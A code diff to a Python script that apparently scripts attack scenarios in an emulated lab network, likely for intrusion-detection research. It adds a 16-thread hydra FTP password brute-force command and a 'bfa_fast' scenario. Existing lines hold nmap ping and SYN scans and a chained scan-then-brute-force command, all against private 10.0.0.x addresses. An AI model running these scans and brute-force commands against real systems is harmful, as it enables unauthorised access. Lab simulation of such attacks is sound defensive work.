@@ -3,6 +3,7 @@ import attacks_b
 from attacks_b import build_net, normal_traffic
 
 attacks_b.ATTACK_HOSTS = {'h1', 'h4', 'h7', 'h17'}
+HYDRA16 = 'timeout 180 hydra -l admin -P /tmp/pass.txt -t 16 -I ftp://10.0.0.18 > /tmp/hydra.txt 2>&1'
 HYDRA = 'timeout 180 hydra -l admin -P /tmp/pass.txt -t 4 -I ftp://10.0.0.18 > /tmp/hydra.txt 2>&1'
 TC = 'for i in $(seq 20); do curl -s -o /dev/null -m 2 -w "%{time_connect}\\n" http://10.0.0.18/; done'
 RAND = "shuf -i 0-255 | sed 's/^/10.0.0./' | xargs -P 16 -I{} nmap -sn -n {} -oG - | grep 'Status: Up' > /tmp/scan_sn.txt"
@@ -10,6 +11,7 @@ SCEN = {
     'scan':      [('h1', 'nmap -sn -n 10.0.0.0/24 -oG /tmp/scan_sn.txt')],
     'scan_rand': [('h1', RAND)],
     'bfa':       [('h7', HYDRA)],
+    'bfa_fast':  [('h7', HYDRA16)],
     'chain':     [('h1', RAND + '; nmap -sS -n -p 21,80 --open 10.0.0.18 -oG /tmp/scan_ss.txt; ' + HYDRA)],
     'stealth':   [('h4', f'{TC} > /tmp/tc_before.txt; '
                          'ping -c 30 -i 0.2 10.0.0.18 > /tmp/rtt_real.txt; '
